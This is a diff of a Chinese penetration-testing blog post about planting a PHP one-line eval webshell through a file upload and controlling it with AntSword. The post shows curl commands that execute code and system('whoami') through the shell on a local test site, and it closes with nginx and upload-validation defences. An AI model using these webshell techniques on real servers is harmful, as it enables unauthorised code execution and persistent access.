@@ -1,7 +1,7 @@
 ---
 title: 一句话木马和蚁剑：拿到上传点之后怎么把权限稳住
 date: 2026-11-26
-updated: 2026-12-02
+updated: 2026-12-05
 category: 渗透测试
 tags: [一句话木马, 蚁剑, 文件上传, 后渗透]
 excerpt: 上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。
@@ -24,14 +24,11 @@ excerpt: 上传点打通只是第一步，把 payload 换成一句话木马再�
 
 2、拆开看这三部分。$_POST["pass"] 接收名为 pass 的参数，eval 把参数内容当 PHP 代码执行，@ 压掉报错。所以发什么代码，服务器就执行什么。它小到能塞进图片注释段、能塞进伪装过 Content-Type 的文件里，这就是它流行的原因。
 
-3、起站点，先用 curl 确认木马活着，别急着开客户端。
+3、在 Windows 物理机 PowerShell 里启动本地站点，先用 curl.exe 确认木马正常响应，再开客户端。
 
-```bash
-php -S 0.0.0.0:8080 -t D:\phpstudy_pro\WWW
-```
-
-```bash
-curl -s -X POST --data "pass=echo 7*7;" http://127.0.0.1:8080/shell.php
+```powershell
+php -S 0.0.0.0:8080 -t "D:\phpstudy_pro\WWW"
+curl.exe -s -X POST --data "pass=echo 7*7;" http://127.0.0.1:8080/shell.php
 ```
 
 输出：
@@ -40,10 +37,10 @@ curl -s -X POST --data "pass=echo 7*7;" http://127.0.0.1:8080/shell.php
 49
 ```
 
-4、再要一个身份。
+4、继续在 Windows 物理机查当前执行账号。
 
-```bash
-curl -s -X POST --data "pass=system('whoami');" http://127.0.0.1:8080/shell.php
+```powershell
+curl.exe -s -X POST --data "pass=system('whoami');" http://127.0.0.1:8080/shell.php
 ```
 
 输出：
@@ -92,4 +89,4 @@ location ^~ /uploads/ { location ~ \.php$ { deny all; } }
 
 一句话木马本身没什么技术含量，一行 PHP 而已。它能成事，是因为它前面那些环节都没做：上传点没校验、目录能执行、文件名随便起。
 
-所以修的时候不要盯着这一行代码改，回头看上传接口和 Web 服务器的配置。防守的落点在配置，不在特征码。
+所以修复的重点要放在上传接口校验和 Web 服务器目录权限配置上，单靠查杀特征码拦不住变形木马。
